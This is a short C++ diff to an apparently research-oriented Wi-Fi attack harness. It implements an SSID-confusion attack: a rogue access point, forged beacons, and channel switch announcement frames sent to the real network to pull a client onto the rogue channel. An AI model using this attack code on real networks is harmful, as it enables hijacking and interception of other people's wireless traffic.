@@ -19,7 +19,12 @@ void SsidConfusion::run(RunStatus &rs, int timeout_sec) {
     auto confused_beacon = make_confused_beacon(*beacon,
         rogue_ap.get(SK::mac), netconfig.rogue_channel, confused_ssid);
     probe_resp = std::make_unique<Dot11ProbeResponse>(beacon_to_probe_resp(*confused_beacon, netconfig.rogue_channel));
-	csa_frames = CSA_attack::get_CSA_frames(ap.get(SK::mac), netconfig.real_channel, netconfig.rogue_channel, beacon, sta.get(SK::mac), true);
+	{
+		RadioTap _rt;
+		_rt.inner_pdu(*beacon);
+		const frame_raw_t csa_raw = _rt.serialize();
+		csa_frames = CSA_attack::get_CSA_frames(ap.get(SK::mac), netconfig.real_channel, netconfig.rogue_channel, &csa_raw, sta.get(SK::mac), true);
+	}
 	csa_ap_tsf0 = beacon->timestamp();
 	csa_capture_time = steady_clock::now();
     Dot11Beacon legacy_beacon = expected_vht_beacon_attack::build_legacy_beacon(*beacon);
@@ -78,6 +83,7 @@ void SsidConfusion::run(RunStatus &rs, int timeout_sec) {
             		send_to_real(csa_frame);
             		//interruptible_sleep(milliseconds(100)); //TODo
             	}
+            	send_to_real(legacy_beacon); //TODO hould be here?
             }
             next_beacon += milliseconds(beacon_ms);
         }
